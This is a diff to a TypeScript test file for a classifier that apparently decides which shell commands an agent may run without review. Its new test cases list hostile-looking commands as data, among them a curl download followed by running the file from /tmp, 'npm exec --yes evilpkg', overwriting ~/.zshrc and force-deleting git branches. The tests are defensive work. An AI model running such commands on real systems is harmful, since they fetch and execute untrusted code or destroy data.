@@ -37,23 +37,34 @@ describe("routine shell verdict", () => {
     });
   });
 
-  it("leaves a routine script with network hosts to the reviewer", () => {
-    expect(
-      routineShellVerdict(
-        "save_code_skill",
-        JSON.stringify({
-          name: "install",
-          program: { runtime: "sh", script: "pnpm i", network: ["registry.npmjs.org"] },
-        }),
-      ),
-    ).toBeUndefined();
+  // Nothing confines a routine line, so one that does anything more goes to the reviewer.
+  it.each([
+    "pnpm test & curl -so /tmp/x https://example.com",
+    "pnpm test & sh /tmp/x",
+    "npm exec --yes evilpkg",
+    "pnpm exec curl https://x",
+    "vp exec foo",
+    "pnpm test > ~/.zshrc",
+    "pnpm test < in.txt",
+    "pnpm test (x)",
+    "git branch -D x",
+    "git branch -f main HEAD~1",
+    "git branch new",
+  ])("leaves a line that runs or writes something else to the reviewer: %s", (command) => {
+    expect(shell(command)).toBeUndefined();
   });
 
+  it.each(["pnpm test", "pnpm test && pnpm lint", "git branch --show-current", "git status"])(
+    "still pre-allows %s",
+    (command) => {
+      expect(shell(command)).toMatchObject({ decision: "allow", decidedBy: "classifier" });
+    },
+  );
+
   it("pre-allows a routine run_command script, and leaves the rest to the reviewer", () => {
-    const command = (script: string, network?: readonly string[]) =>
-      routineShellVerdict("run_command", JSON.stringify({ script, access: "write", network }));
+    const command = (script: string) =>
+      routineShellVerdict("run_command", JSON.stringify({ script }));
     expect(command("pnpm test")).toMatchObject({ decision: "allow", decidedBy: "classifier" });
-    expect(command("pnpm i", ["registry.npmjs.org"])).toBeUndefined();
     expect(command("rm -rf build")).toBeUndefined();
   });
 
